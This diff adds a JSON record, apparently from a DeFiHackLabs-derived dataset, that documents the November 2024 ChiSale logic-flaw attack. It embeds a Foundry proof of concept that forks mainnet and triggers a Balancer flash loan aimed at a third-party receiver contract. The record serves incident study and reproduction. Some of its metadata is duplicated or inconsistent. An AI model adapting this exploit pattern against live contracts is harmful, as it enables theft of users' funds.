@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20241107_chisale",
+  "slug": "chisale_logicflaw",
+  "vuln_type": "Logic Flaw",
+  "protocol_name": "ChiSale",
+  "attack_date": "2024-11-07",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "ChiSale - Logic Flaw - Lost: $16.3 K - Lost: $16.3 K",
+  "poc_template": "pragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 16.3k USD\n// Attacker : https://bscscan.com/address/0xe60329a82c5add1898ba273fc53835ac7e6fd5ca\n// Attack Contract : \n// Vulnerable Contract : https://etherscan.io/address/0x050163597d9905ba66400f7b3ca8f2ef23df702d\n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0x586a2a4368a1a45489a8a9b4273509b524b672c33e6c544d2682771b44f05e87\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0x050163597d9905ba66400f7b3ca8f2ef23df702d\n\n// @Analysis\n// Post-mortem : https://x.com/TenArmorAlert/status/1854357930382156107\n// Twitter Guy : https://x.com/TenArmorAlert/status/1854357930382156107\n// Hacking God : N/A\n\naddress constant weth9 = 0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2;\naddress constant ProtocolFeesCollector = 0xce88686553686DA562CE7Cea497CE749DA109f9F;\naddress constant attacker = 0xEE4073183E07Aa0FC1B96D6308793840f02B6e88;\naddress constant addr1 = 0x931b8905C310Ab133373f50ba66FEba2793F80eA;\naddress constant addr2 = 0xBA12222222228d8Ba445958a75a0704d566BF2C8;\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 21132838 - 1);\n    }\n    \n    function testPoC() public {\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", address(attacker).balance, 18);\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC();\n        attC.flashLoan();\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", address(attacker).balance, 18);\n    }\n}\n\n// 0xBA12222222228d8Ba445958a75a0704d566BF2C8\ncontract AttackerC {\n    address private constant VAULT = addr2;\n    address private constant RECEIVER = addr1;\n    address private constant WETH = weth9;\n\n    function flashLoan() public {\n        address[] memory tokens = new address[](1);\n        tokens[0] = WETH;\n        uint256[] memory amounts = new uint256[](1);\n        amounts[0] = 25000 * 1e18;\n        bytes memory userData = \"\";\n\n        (bool ok, ) = VAULT.call(\n            abi.encodeWithSelector(\n                IBalancerVaultLocal.flashLoan.selector,\n                RECEIVER,\n                tokens,\n                amounts,\n                userData\n            )\n        );\n        require(ok, \"flashLoan failed\");\n    }\n  \n    function receiveFlashLoan(address[] memory, uint256[] memory, uint256[] memory, bytes memory) external {\n    }\n}\n\ninterface IWETH9 {\n\tfunction transfer(address, uint256) external returns (bool);\n\tfunction balanceOf(address) external returns (uint256); \n}\ninterface IProtocolFeesCollector {\n\tfunction getFlashLoanFeePercentage() external returns (uint256); \n}\n\ninterface IBalancerVaultLocal {\n    function flashLoan(\n        address recipient,\n        address[] calldata tokens,\n        uint256[] calldata amounts,\n        bytes calldata userData\n    ) external;\n}",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-11/ChiSale_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$16.3 K"
+  }
+}
